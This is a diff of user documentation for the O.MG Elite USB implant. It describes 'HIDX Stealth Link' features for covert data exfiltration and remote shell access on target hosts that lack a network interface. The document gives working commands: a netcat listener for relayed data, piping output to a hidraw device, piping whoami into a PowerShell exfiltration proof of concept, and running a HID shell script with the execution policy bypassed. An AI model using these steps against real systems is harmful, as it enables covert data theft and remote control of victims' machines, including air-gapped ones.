@@ -3,9 +3,9 @@ This page contains status and instructions for the Elite features. All of these 
 
 - Elite Features:
   * [Partition Editor (increase payload slots)](#partition-editor-increase-payload-slots)
-  * [HIDX](#hidx)
-    - [Covert Exfil](#hidx---covert-exfil)
-    - [Air Gap Host Comms](#hidx---air-gap-host-comms)
+  * [HIDX Stealth Link](#hidx-stealth-link)
+    - [Covert Exfiltration](#covert-exfiltration)
+    - [Remote Shell](#remote-shell-access)
   * [C2](#c2)
 
 # Partition Editor (increase payload slots) #
@@ -21,10 +21,10 @@ If you wish to save larger payloads, simply increase the Size.
 
 When you apply the change, your device will apply the new values and reboot.
 
-# HIDX #
-HIDX is the shorthand/codename we are using during development to describe the multiple functions surrounding Covert Exfil and Air Gap Host Comms. 
+# HIDX Stealth Link #
+HIDX Stealth Link, short HIDX, is the shorthand/codename we are using during development to describe the multiple functions surrounding Covert Exfiltration and Remote Shell access on systems without the usage of a network interface. 
 
-## HIDX - Covert Exfil
+## Covert Exfiltration
 Using the USB control channel to accept data from the target host, the O.MG Elite device will write the received data to its internal storage.
 Received data can be stored onto the OMG device itself or you can use the OMG device as a proxy to relay received information to a waiting listener.
 
@@ -47,13 +47,13 @@ Exfiltrated data will now be saved onto the OMG devices flash storage and can be
 
 Afterwards, data can be received via the listening host. Any language or tool that supports a listening TCP socket can be used with the OMG device. The easiest example is utilizing nc (netcat) to create a persistent listener to receive the relayed data: ```nc -kvl 0.0.0.0 1234```
 
-## Covert-Exfil in action ##
+## Covert-Exfiltration in Action ##
 After you have configured HIDX to your need, exfiltrating data is easy and straight forward:
 - **Linux**: If your target is a Linux host, exfiltrating data is as easy as piping output to the OMG device. Depending on the distro, elevated privileges may be required. After inserting the OMG device, you have to identify the endpoint: ```dmesg|grep hidraw|grep hiddev|grep input2|tail -n1|awk -F ',' '{print $2}'|awk -F ':' '{print $1}'```. Depending on the output, exfiltration is as easy as piping the output to the defined endpoint: ```echo output > /dev/hidraw3```.
 - **Windows**: If your target is a Windows host, exfiltration can be performed by importing the HIDXExfil POC via powershell, which can be downloaded [here](https://github.com/O-MG/O.MG-Firmware/tree/beta/tools/HIDX/powershell). Afterwards you can exfiltrate data by piping output to the function: ```whoami | HIDXExfil```. For more advanced usage, refer to the POCs' description. 
 
 
-## HIDX - Air Gap Host Comms
+## Remote Shell Access
 Using the USB control channel to accept data from the target host, the O.MG Elite device will relay the data over it's wifi radio to a connected "Catcher" server. This can be operated to send and receive data from/to the target host creating remote code execution.
 
 Right now as part of Early Access, Linux as also Windows systems are supported as part of our reference implementations. Other operating systems might be coming later, however any operating system that supports raw HID access from the operating can be supported. Low speed and certain bugs may appear and will be approved over time.
@@ -82,14 +82,14 @@ _The message above refers to the O.MG device successfully connecting to the pyth
 
 When plugging in your OMG Device you must identify the HID Endpoint to use. Setting a specific VID/PID can help with this identification. 
 
-After importing the powershell PoC, `import-module .\win-hidshell.ps1`, the OMG device can be defined simply via the `VendorID` and `ProductID` parameters: `HIDXhell -VendorID D3C0 -ProductID D34D`. When not defined, the PoC uses the default values of the OMG device (D3C0&D3C0).
+After importing the powershell PoC, `import-module .\win-hidshell.ps1`, the OMG device can be defined simply via the `VendorID` and `ProductID` parameters: `HIDXshell -VendorID D3C0 -ProductID D34D`. When not defined, the PoC uses the default values of the OMG device (D3C0&D3C0).
 The system should now be ready to receive commands.
 
 _You may need to allow the execution of scripts via the Execution Policy. The easiest way is to start powershell with the parameter `-executionpolicy bypass`_
 
 ![HIDXhell powershell](https://imgur.com/LGyVCHs.png)
 
-#### Air Gap Host Comms in Action ####
+#### Remote Shell in Action ####
 
 If everything went successful, Powershell commands and syntax can now be used to interact with the system remotely. The execution of wrong or non existent commands can cause the PoC to abort, in such case, the PoC needs to be executed again.
 
